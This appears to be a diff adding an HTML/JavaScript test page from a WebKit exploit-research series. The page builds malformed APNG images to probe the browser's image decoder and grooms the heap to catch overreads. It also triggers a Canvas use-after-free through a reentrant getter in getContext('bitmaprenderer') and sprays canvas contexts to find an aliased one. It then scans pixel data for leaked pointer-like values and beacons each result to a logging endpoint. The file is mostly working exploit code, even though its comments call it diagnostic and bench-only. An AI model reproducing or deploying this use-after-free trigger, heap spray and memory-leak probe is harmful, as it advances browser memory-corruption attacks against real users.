@@ -1,0 +1,397 @@
+<!--
+  P832: Malformed APNG decoder probe + Canvas UAF lane (read-only/diagnostic)
+
+  GOAL (TODO Priority 0, APNG items): test genuinely malformed APNGs that
+  go BEYOND the conforming truncation already covered by V674/V674b
+  (results/phase13_webkit/v674*_20261029.txt, ptrs=0), p595/p595c, p621
+  and p657 (PROBE_INDEX: DONE-DEAD END, 7 variants, zero heap residue).
+  None of those shipped a chunk-length overrun, a corrupted CRC, or a
+  missing IEND combined with a mid-row truncated IDAT. This probe does.
+
+  Variants (all 64x64 RGBA, frame 0 = solid red unless noted):
+    A CONTROL      valid 2-frame APNG, correct CRCs+IEND (baseline decode)
+    B TRUNC-MIDROW IDAT zlib stream cut at 40% (mid-row), chunk length
+                   honest, CRC correct over truncated data, NO IEND
+    C LEN-OVERRUN  IDAT chunk length declares the FULL zlib length but
+                   the file ends 40% into the payload: no CRC bytes,
+                   NO IEND (EOF inside a declared chunk in mid-row)
+    D BADCRC       full valid IDAT data, CRC-32 corrupted, NO IEND
+    E SHORT-FDAT   contrast/control: fcTL declares 64x64 frame 2 but
+                   fdAT holds 1 row only; CRCs correct, IEND present
+                   (the "conforming truncation" class p657 already ran)
+    F UAF-LANE     Canvas UAF (p682 bitmaprenderer pattern) + same-type
+                   spray alias (p566 method): draw the control image and,
+                   if it loaded, the variant-B image through BOTH the
+                   stale wrapper and the alias context; compare pixels.
+                   Read-only: no m_stateStack forging, no AB(768) forge
+                   spray (p648/p650: that lane is dead; p682 Phase B is
+                   the arbitrary-read lane and is out of scope here).
+
+  A bench run proves, per variant: decoder accept/reject (load/error),
+  whether truncated data reaches getImageData non-zero in rows the
+  encoder never wrote (row 63 scan), and whether drawing a malformed
+  frame through a UAF-aliased canvas changes pixel readback vs the
+  alias canvas alone. Heap-pattern grooming (0x41 ABs) precedes variant
+  C so any decoder overread has a distinctive adjacent pattern to leak.
+
+  Beacon contract: p682 pattern in this directory — pooled Image beacons
+  to /beacon.php?tag=P832-<TAG>&data=<DATA>&t=<ms>, every observable
+  beaconed, beacon-before-each-risky-op (native crash loses later
+  beacons, never earlier ones).
+
+  CRASH_CLASS: MODERATE (image decoder + UAF trigger; the WebProcess may
+  die and need a relaunch between runs — one probe per page load).
+  Run on bench only. No payload execution attempts beyond decode/draw.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>P832</title></head>
+<body><pre id="out">P832 — malformed APNG decoder + Canvas UAF lane</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var img=_imgs[_ix++%300];
+  img.src='/beacon.php?tag=P832-'+encodeURIComponent(tag)+'&data='+encodeURIComponent(String(d).slice(0,900))+'&t='+Date.now();
+}
+window.addEventListener('error',function(e){
+  try{bk('ERR',String(e.message||'error').slice(0,120));}catch(_){}
+});
+
+function hex2(v){return ('0'+(v&255).toString(16)).slice(-2);}
+function hex32(v){return ('00000000'+(v>>>0).toString(16)).slice(-8);}
+
+/*__P832_BUILDERS_START__*/
+/* Pure PNG/APNG builders (no DOM) — offline harness slices this block. */
+var PNG_SIG=new Uint8Array([137,80,78,71,13,10,26,10]);
+
+var _crcT=null;
+function crc32(buf){
+  if(!_crcT){
+    _crcT=new Int32Array(256);
+    for(var n=0;n<256;n++){
+      var c=n;
+      for(var k=0;k<8;k++) c=(c&1)?(0xEDB88320^(c>>>1)):(c>>>1);
+      _crcT[n]=c;
+    }
+  }
+  var crc=-1;
+  for(var i=0;i<buf.length;i++) crc=_crcT[(crc^buf[i])&255]^(crc>>>8);
+  return (crc^-1)>>>0;
+}
+function adler32(data){
+  var a=1,b=0;
+  for(var i=0;i<data.length;i++){a=(a+data[i])%65521;b=(b+a)%65521;}
+  return ((b<<16)|a)>>>0;
+}
+function zlibStored(data){
+  var blocks=[];
+  blocks.push(0x78,0x01);
+  var off=0;
+  if(data.length===0) blocks.push(1,0,0,255,255);
+  while(off<data.length){
+    var blen=Math.min(data.length-off,65535);
+    var last=(off+blen>=data.length)?1:0;
+    blocks.push(last,blen&255,(blen>>>8)&255,(~blen)&255,((~blen)>>>8)&255);
+    for(var i=0;i<blen;i++) blocks.push(data[off+i]);
+    off+=blen;
+  }
+  var ad=adler32(data);
+  blocks.push((ad>>>24)&255,(ad>>>16)&255,(ad>>>8)&255,ad&255);
+  return new Uint8Array(blocks);
+}
+function w32be(arr,off,v){
+  arr[off]=(v>>>24)&255;arr[off+1]=(v>>>16)&255;arr[off+2]=(v>>>8)&255;arr[off+3]=v&255;
+}
+/* declaredLen may differ from data.length (len-overrun variant);
+   appendCrc=false ends the file inside the declared payload. */
+function makeChunk(type,data,badCrc,declaredLen,appendCrc){
+  var dlen=(declaredLen===undefined)?data.length:declaredLen;
+  var withCrc=(appendCrc===undefined)?true:appendCrc;
+  var out=new Uint8Array(8+data.length+(withCrc?4:0));
+  w32be(out,0,dlen);
+  for(var i=0;i<4;i++) out[4+i]=type.charCodeAt(i);
+  out.set(data,8);
+  if(withCrc){
+    var ci=new Uint8Array(4+data.length);
+    ci.set(out.subarray(4,8),0);ci.set(data,4);
+    var c=crc32(ci);
+    if(badCrc) c=(c^0xFFFFFFFF)>>>0;
+    w32be(out,8+data.length,c);
+  }
+  return out;
+}
+function mkIHDR(w,h){
+  var d=new Uint8Array(13);
+  w32be(d,0,w);w32be(d,4,h);d[8]=8;d[9]=6;d[10]=0;d[11]=0;d[12]=0;
+  return makeChunk('IHDR',d,false);
+}
+function mkACTL(nframes,nplays){
+  var d=new Uint8Array(8);w32be(d,0,nframes);w32be(d,4,nplays);
+  return makeChunk('acTL',d,false);
+}
+function mkFCTL(seq,w,h,x,y,dispose,blend){
+  var d=new Uint8Array(26);
+  w32be(d,0,seq);w32be(d,4,w);w32be(d,8,h);w32be(d,12,x);w32be(d,16,y);
+  d[20]=0;d[21]=1;d[22]=0;d[23]=10;d[24]=dispose;d[25]=blend;
+  return makeChunk('fcTL',d,false);
+}
+function mkIEND(){return makeChunk('IEND',new Uint8Array(0),false);}
+function rowsRGBA(w,h,r,g,b,a){
+  var rowLen=1+w*4;
+  var raw=new Uint8Array(rowLen*h);
+  for(var y=0;y<h;y++){
+    raw[y*rowLen]=0;
+    for(var x=0;x<w;x++){
+      var o=y*rowLen+1+x*4;
+      raw[o]=r;raw[o+1]=g;raw[o+2]=b;raw[o+3]=a;
+    }
+  }
+  return raw;
+}
+function concatBytes(list){
+  var n=0,i;
+  for(i=0;i<list.length;i++) n+=list[i].length;
+  var out=new Uint8Array(n),off=0;
+  for(i=0;i<list.length;i++){out.set(list[i],off);off+=list[i].length;}
+  return out;
+}
+function fdatChunk(seq,rawRows){
+  var z=zlibStored(rawRows);
+  var d=new Uint8Array(4+z.length);
+  w32be(d,0,seq);d.set(z,4);
+  return makeChunk('fdAT',d,false);
+}
+var W=64,H=64;
+function buildControl(){
+  var red=rowsRGBA(W,H,255,0,0,255);
+  var green=rowsRGBA(W,H,0,255,0,255);
+  return concatBytes([
+    PNG_SIG,mkIHDR(W,H),mkACTL(2,0),
+    mkFCTL(0,W,H,0,0,0,0),
+    makeChunk('IDAT',zlibStored(red),false),
+    mkFCTL(1,W,H,0,0,0,0),
+    fdatChunk(2,green),
+    mkIEND()
+  ]);
+}
+function truncZ(fullZ){
+  return fullZ.slice(0,Math.floor(fullZ.length*0.4));
+}
+function buildTruncMidRow(){
+  var red=rowsRGBA(W,H,255,0,0,255);
+  var cut=truncZ(zlibStored(red));
+  return concatBytes([
+    PNG_SIG,mkIHDR(W,H),mkACTL(1,0),
+    mkFCTL(0,W,H,0,0,0,0),
+    makeChunk('IDAT',cut,false)
+    /* no IEND: EOF mid-frame, mid-row */
+  ]);
+}
+function buildLenOverrun(){
+  var red=rowsRGBA(W,H,255,0,0,255);
+  var fullZ=zlibStored(red);
+  var cut=truncZ(fullZ);
+  return concatBytes([
+    PNG_SIG,mkIHDR(W,H),mkACTL(1,0),
+    mkFCTL(0,W,H,0,0,0,0),
+    makeChunk('IDAT',cut,false,fullZ.length,false)
+    /* declared length overruns file; no CRC bytes, no IEND */
+  ]);
+}
+function buildBadCrcNoIend(){
+  var red=rowsRGBA(W,H,255,0,0,255);
+  return concatBytes([
+    PNG_SIG,mkIHDR(W,H),mkACTL(1,0),
+    mkFCTL(0,W,H,0,0,0,0),
+    makeChunk('IDAT',zlibStored(red),true)
+    /* corrupted CRC-32, no IEND */
+  ]);
+}
+function buildShortFdat(){
+  var red=rowsRGBA(W,H,255,0,0,255);
+  var oneRow=rowsRGBA(W,1,0,255,0,255);
+  return concatBytes([
+    PNG_SIG,mkIHDR(W,H),mkACTL(2,0),
+    mkFCTL(0,W,H,0,0,0,0),
+    makeChunk('IDAT',zlibStored(red),false),
+    mkFCTL(1,W,H,0,0,0,0),
+    fdatChunk(2,oneRow),
+    mkIEND()
+  ]);
+}
+/*__P832_BUILDERS_END__*/
+
+/* ================= pixel scan (read-only) ================= */
+function scanCanvas(cv,label){
+  var ctx=cv.getContext('2d');
+  if(!ctx){bk(label+'-NOCTX','');return null;}
+  var img;
+  try{img=ctx.getImageData(0,0,W,H);}
+  catch(e){bk(label+'-GIDERR',e.name);return null;}
+  var d=img.data,nz=0,firstNz=-1,ptrLike=0;
+  for(var i=0;i<d.length;i++){
+    if(d[i]!==0){nz++;if(firstNz<0)firstNz=i;}
+  }
+  for(var q=0;q+8<=d.length;q+=8){
+    var lo=(d[q]|(d[q+1]<<8)|(d[q+2]<<16)|(d[q+3]<<24))>>>0;
+    var hi=(d[q+4]|(d[q+5]<<8)|(d[q+6]<<16)|(d[q+7]<<24))>>>0;
+    if(hi>0&&hi<0x10000&&lo!==0) ptrLike++;
+  }
+  var hexAt='';
+  if(firstNz>=0){
+    for(var j=0;j<8&&firstNz+j<d.length;j++) hexAt+=hex2(d[firstNz+j]);
+  }
+  var rowLen=W*4,row63=(H-1)*rowLen;
+  var r0=d[0]+','+d[1]+','+d[2]+','+d[3];
+  var r63=d[row63]+','+d[row63+1]+','+d[row63+2]+','+d[row63+3];
+  bk(label+'-SCAN','nz='+nz+'|firstNz='+firstNz+'|hexAt='+hexAt+
+     '|ptrLike='+ptrLike+'|row0='+r0+'|row63x0='+r63);
+  say(label+': nz='+nz+' firstNz='+firstNz+' ptrLike='+ptrLike+' row0='+r0+' row63='+r63);
+  return {nz:nz,firstNz:firstNz,ptrLike:ptrLike,data:d};
+}
+
+var loadedImgs={};
+function loadVariant(name,bytes){
+  return new Promise(function(resolve){
+    bk(name+'-BUILD','len='+bytes.length);
+    var url=URL.createObjectURL(new Blob([bytes],{type:'image/png'}));
+    var img=new Image();
+    var settled=false;
+    var timer=setTimeout(function(){
+      if(settled)return;settled=true;
+      bk(name+'-TIMEOUT','4s');URL.revokeObjectURL(url);resolve(false);
+    },4000);
+    img.onload=function(){
+      if(settled)return;settled=true;clearTimeout(timer);
+      loadedImgs[name]=img;
+      bk(name+'-LOAD','ok|w='+img.naturalWidth+'|h='+img.naturalHeight);
+      var cv=document.createElement('canvas');cv.width=W;cv.height=H;
+      var ctx=cv.getContext('2d');
+      if(ctx){
+        try{ctx.drawImage(img,0,0);bk(name+'-DRAW','ok');}
+        catch(e){bk(name+'-DRAWERR',e.name);}
+        scanCanvas(cv,name);
+      }
+      URL.revokeObjectURL(url);resolve(true);
+    };
+    img.onerror=function(){
+      if(settled)return;settled=true;clearTimeout(timer);
+      bk(name+'-LOADERR','decoder-rejected');
+      say(name+': decoder rejected');
+      URL.revokeObjectURL(url);resolve(false);
+    };
+    img.src=url;
+  });
+}
+
+function groom(){
+  var keep=[];
+  for(var i=0;i<256;i++){
+    var ab=new ArrayBuffer(256);
+    new Uint8Array(ab).fill(0x41);
+    keep.push(ab);
+  }
+  for(var j=0;j<64;j++){
+    var ab2=new ArrayBuffer(768);
+    new Uint8Array(ab2).fill(0xCC);
+    keep.push(ab2);
+  }
+  window.__p832groom=keep;
+  bk('GROOM','256x256B-0x41+64x768B-0xCC');
+}
+
+/* ================= Canvas UAF lane (same-type only) ================= */
+async function uafLane(){
+  bk('F0','uaf-lane-start');
+  say('Phase F: Canvas UAF lane...');
+  var innerCtx=null,getterRan=false;
+  var uafCanvas=document.createElement('canvas');
+  uafCanvas.width=W;uafCanvas.height=H;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){
+    getterRan=true;
+    innerCtx=uafCanvas.getContext('2d');
+    if(innerCtx) innerCtx.lineWidth=1.0;
+    return true;
+  }});
+  try{uafCanvas.getContext('bitmaprenderer',opts);}
+  catch(e){bk('F-ERR',e.name);}
+  bk('F1','getter='+getterRan+'|ctx='+(innerCtx?'OK':'NULL'));
+  if(!innerCtx){bk('F-SKIP','no-uaf-ctx');return;}
+
+  var spray=[];
+  for(var i=0;i<80;i++){
+    var sc=document.createElement('canvas');sc.width=4;sc.height=4;
+    var sx=sc.getContext('2d');
+    if(sx){
+      try{sx.setTransform(100+i,0,0,1,0,0);}catch(e){}
+      spray.push(sx);
+    }else spray.push(null);
+  }
+  var aliasIdx=-1;
+  try{
+    var t=innerCtx.getTransform();
+    for(var k=0;k<spray.length;k++){
+      if(spray[k]&&t.a>=100&&t.a<180){aliasIdx=k;break;}
+    }
+  }catch(e){bk('F-ALIAS-ERR',e.name);}
+  bk('F-ALIAS','idx='+aliasIdx);
+  if(aliasIdx<0||!spray[aliasIdx]){bk('F-SKIP','no-alias');return;}
+  var alias=spray[aliasIdx];
+
+  var ctrl=loadedImgs['A'];
+  if(ctrl){
+    bk('F2-BEFORE','draw-control-via-alias');
+    try{alias.drawImage(ctrl,0,0);bk('F2-AFTER','draw-control-via-alias-ok');}
+    catch(e){bk('F2-ERR',e.name);}
+    scanCanvas(alias.canvas,'F2-ALIAS');
+  }else bk('F2-SKIP','no-control-img');
+
+  var trunc=loadedImgs['B'];
+  if(trunc){
+    bk('F3-BEFORE','draw-trunc-via-stale');
+    try{innerCtx.drawImage(trunc,0,0);bk('F3-AFTER','draw-trunc-via-stale-ok');}
+    catch(e){bk('F3-ERR',e.name);}
+    try{
+      var staleImg=innerCtx.getImageData(0,0,4,4);
+      bk('F3-STALE-GID','len='+staleImg.data.length+'|b0='+staleImg.data[0]);
+    }catch(e){bk('F3-STALE-ERR',e.name);}
+    scanCanvas(alias.canvas,'F3-ALIAS');
+  }else bk('F3-SKIP','no-trunc-img');
+}
+
+/* ================= main ================= */
+async function main(){
+  bk('BOOT','p832-malformed-apng+uaf-lane');
+  say('P832 start: A control, B trunc-midrow, [groom], C len-overrun, D badcrc, E shortfdat, F uaf-lane');
+
+  await loadVariant('A',buildControl());
+  await loadVariant('B',buildTruncMidRow());
+  groom();
+  await loadVariant('C',buildLenOverrun());
+  await loadVariant('D',buildBadCrcNoIend());
+  await loadVariant('E',buildShortFdat());
+  try{await uafLane();}
+  catch(e){bk('F-ERR',e.name+':'+String(e.message||'').slice(0,60));}
+
+  bk('DONE','complete');
+  say('P832 complete.');
+}
+main().catch(function(e){
+  try{bk('DONE','error:'+e.name);}catch(_){}
+});
+
+var reloadToken='';
+function checkReload(){
+  try{var x=new XMLHttpRequest();x.open('GET','/reload.txt?t='+Date.now(),true);x.timeout=3000;
+  x.onload=function(){var tok=x.responseText.trim();if(tok&&reloadToken&&tok!==reloadToken){setTimeout(function(){location.reload(true)},1000);return;}reloadToken=tok;};x.send();}catch(e){}
+}
+setInterval(checkReload,5000);
+setTimeout(function(){bk('ALIVE-10s','');},10000);
+</script>
+</body></html>
